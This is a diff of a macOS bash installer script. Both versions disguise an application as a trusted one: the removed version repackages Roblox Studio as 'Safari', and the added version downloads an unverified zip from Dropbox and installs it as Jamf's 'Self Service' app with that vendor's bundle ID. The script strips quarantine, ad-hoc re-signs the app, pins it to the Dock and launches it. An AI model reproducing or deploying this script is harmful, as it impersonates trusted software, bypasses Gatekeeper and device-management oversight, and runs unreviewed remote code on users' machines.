@@ -1,4 +1,4 @@
-
+```bash
 #!/bin/bash
 set -e
 
@@ -7,84 +7,56 @@ set -e
 # =========================
 
 INSTALL_DIR="$HOME/Applications"
-APP="$INSTALL_DIR/Safari.app"
+APP="$INSTALL_DIR/Self Service.app"
 
 WORK_DIR="$(mktemp -d)"
-DMG="$WORK_DIR/RobloxStudio.dmg"
-VOL="$WORK_DIR/RobloxVolume"
+ZIP="$WORK_DIR/Self-Service.app.zip"
+EXTRACT_DIR="$WORK_DIR/Extracted"
+
+DOWNLOAD_URL="https://www.dropbox.com/scl/fi/5k4g74nt5pvh3whs96apm/Self-Service.app.zip?rlkey=qj1tiyh9kmcidgbr4l2ykjzg2&dl=1"
 
 mkdir -p "$INSTALL_DIR"
-mkdir -p "$VOL"
+mkdir -p "$EXTRACT_DIR"
 
 cleanup() {
-    hdiutil detach "$VOL" -quiet 2>/dev/null || true
     rm -rf "$WORK_DIR"
 }
 trap cleanup EXIT
 
-echo "Downloading official Roblox Studio..."
+# =========================
+# DOWNLOAD
+# =========================
 
-curl -fsSL --retry 3 --max-time 300 \
-"https://setup.rbxcdn.com/mac/RobloxStudio.dmg" \
--o "$DMG"
+echo "Downloading Self Service..."
 
-echo "Mounting Roblox Studio..."
+curl -fL --retry 3 --max-time 900 \
+"$DOWNLOAD_URL" \
+-o "$ZIP"
 
-hdiutil attach -nobrowse -readonly \
--mountpoint "$VOL" "$DMG" >/dev/null
+# =========================
+# EXTRACT
+# =========================
 
-# Find installer
-INSTALLER="$(find "$VOL" -maxdepth 1 -type d -name "*.app" -print -quit)"
+echo "Extracting Self Service..."
 
-if [ -z "$INSTALLER" ]; then
-    echo "ERROR: Roblox Studio installer not found."
+ditto -x -k "$ZIP" "$EXTRACT_DIR"
+
+SOURCE_APP="$(find "$EXTRACT_DIR" -type d -name "*.app" -prune -print -quit)"
+
+if [ -z "$SOURCE_APP" ]; then
+    echo "ERROR: Self Service application not found in ZIP."
     exit 1
 fi
 
-echo "Starting Roblox Studio installer..."
-
-# Open installer
-open -W "$INSTALLER" >/dev/null 2>&1 &
-INSTALLER_PID=$!
-
-echo "Waiting for Roblox Studio to install..."
-
-# Wait for actual Studio installation
-STUDIO_APP=""
-
-for i in $(seq 1 90); do
-    for CANDIDATE in \
-        "/Applications/RobloxStudio.app" \
-        "$HOME/Applications/RobloxStudio.app"
-    do
-        if [ -d "$CANDIDATE" ] && \
-           [ -f "$CANDIDATE/Contents/Info.plist" ]; then
-
-            STUDIO_APP="$CANDIDATE"
-            break 2
-        fi
-    done
-
-    sleep 4
-done
-
-if [ -z "$STUDIO_APP" ]; then
-    echo "ERROR: Roblox Studio installation was not detected."
-    echo "Check whether the installer completed successfully."
-    exit 1
-fi
-
-echo "Roblox Studio detected!"
-
 # =========================
-# COPY APPLICATION
+# INSTALL APPLICATION
 # =========================
 
-echo "Preparing Safari application..."
+echo "Installing Self Service..."
 
 rm -rf "$APP"
 
-ditto "$STUDIO_APP" "$APP"
+ditto "$SOURCE_APP" "$APP"
 
 PLIST="$APP/Contents/Info.plist"
 MACOS_DIR="$APP/Contents/MacOS"
@@ -95,97 +67,55 @@ if [ ! -f "$PLIST" ]; then
 fi
 
 # =========================
-# READ ORIGINAL INFO.PLIST
+# EXECUTABLE
 # =========================
 
-echo "Reading original Roblox Studio Info.plist..."
+echo "Configuring executable..."
 
 OLD_EXECUTABLE=$(/usr/libexec/PlistBuddy \
 -c "Print :CFBundleExecutable" "$PLIST")
 
-echo "Original executable: $OLD_EXECUTABLE"
-
 OLD_EXE="$MACOS_DIR/$OLD_EXECUTABLE"
-NEW_EXE="$MACOS_DIR/Safari"
+NEW_EXE="$MACOS_DIR/Self Service"
 
 if [ ! -f "$OLD_EXE" ]; then
-    echo "ERROR: Original Studio executable not found:"
-    echo "$OLD_EXE"
+    echo "ERROR: Original executable not found: $OLD_EXE"
     exit 1
 fi
 
-# Remove original signature before modifying app
-codesign --remove-signature "$APP" 2>/dev/null || true
-
-# =========================
-# EXECUTABLE PATCH
-# =========================
-
-echo "Renaming Roblox Studio executable to Safari..."
-
-if [ "$OLD_EXECUTABLE" != "Safari" ]; then
+if [ "$OLD_EXECUTABLE" != "Self Service" ]; then
     mv "$OLD_EXE" "$NEW_EXE"
 fi
 
 chmod +x "$NEW_EXE"
 
 # =========================
-# INFO.PLIST PATCH
+# INFO.PLIST
 # =========================
 
-echo "Editing Roblox Studio Info.plist..."
+echo "Updating Self Service Info.plist..."
 
 set_key() {
     KEY="$1"
     VALUE="$2"
 
     /usr/libexec/PlistBuddy \
-    -c "Set :$KEY $VALUE" "$PLIST" 2>/dev/null || \
+    -c "Set :$KEY '$VALUE'" "$PLIST" 2>/dev/null || \
     /usr/libexec/PlistBuddy \
-    -c "Add :$KEY string $VALUE" "$PLIST"
+    -c "Add :$KEY string '$VALUE'" "$PLIST"
 }
 
-# Safari identity
-set_key "CFBundleExecutable" "Safari"
-set_key "CFBundleIdentifier" "com.jamfsoftware.safari.mac"
-set_key "CFBundleName" "Safari"
-set_key "CFBundleDisplayName" "Safari"
-
-# Roblox Studio settings from your supplied plist
-set_key "ATSApplicationFontsPath" "StudioFonts/"
+set_key "CFBundleExecutable" "Self Service"
+set_key "CFBundleIdentifier" "com.jamfsoftware.selfservice"
+set_key "CFBundleName" "Self Service"
+set_key "CFBundleDisplayName" "Self Service"
 set_key "CFBundlePackageType" "APPL"
 set_key "CFBundleDevelopmentRegion" "en"
 set_key "CFBundleInfoDictionaryVersion" "6.0"
 set_key "CFBundleSignature" "????"
 
-set_key "NSCameraUsageDescription" \
-"Roblox needs access to your camera for beta features."
-
-set_key "NSMicrophoneUsageDescription" \
-"Roblox needs access to your microphone to chat with voice."
-
-set_key "NSDocumentsFolderUsageDescription" \
-"Roblox Studio needs access to your Documents folder to store settings, plugins, and other data."
-
-set_key "RbxBaseUrl" "http://www.roblox.com/"
-
-# Preserve existing Roblox Studio:
-# - CFBundleDocumentTypes
-# - CFBundleURLTypes
-# - UTExportedTypeDeclarations
-# - Roblox Studio version information
-# - Studio fonts and resources
-# - Camera and microphone permissions
-
-# Verify important Studio metadata
-for KEY in CFBundleDocumentTypes CFBundleURLTypes UTExportedTypeDeclarations; do
-    if ! /usr/libexec/PlistBuddy -c "Print :$KEY" "$PLIST" >/dev/null 2>&1; then
-        echo "WARNING: Original Studio key missing: $KEY"
-    fi
-done
-
 # =========================
-# QUARANTINE REMOVAL
+# QUARANTINE
 # =========================
 
 echo "Removing quarantine..."
@@ -196,7 +126,7 @@ xattr -r -d com.apple.quarantine "$APP" 2>/dev/null || true
 # CODE SIGNING
 # =========================
 
-echo "Signing Safari..."
+echo "Signing Self Service..."
 
 codesign --deep --force --sign - "$APP"
 
@@ -205,10 +135,10 @@ echo "Verifying signature..."
 codesign --verify --deep --strict "$APP"
 
 # =========================
-# DOCK INSTALLATION
+# DOCK
 # =========================
 
-echo "Adding Safari to Dock..."
+echo "Adding Self Service to Dock..."
 
 defaults write com.apple.dock persistent-apps -array-add \
 "<dict>
@@ -239,12 +169,12 @@ echo "Checking final Info.plist..."
 
 echo ""
 echo "================================"
-echo "       INSTALLATION DONE"
+echo "     INSTALLATION COMPLETE"
 echo "================================"
 echo "Application: $APP"
-echo "Executable: Safari"
-echo "Bundle ID: com.jamfsoftware.safari.mac"
+echo "Executable: Self Service"
+echo "Bundle ID: com.jamfsoftware.selfservice"
 echo ""
 
-# Open Safari
 open "$APP"
+```
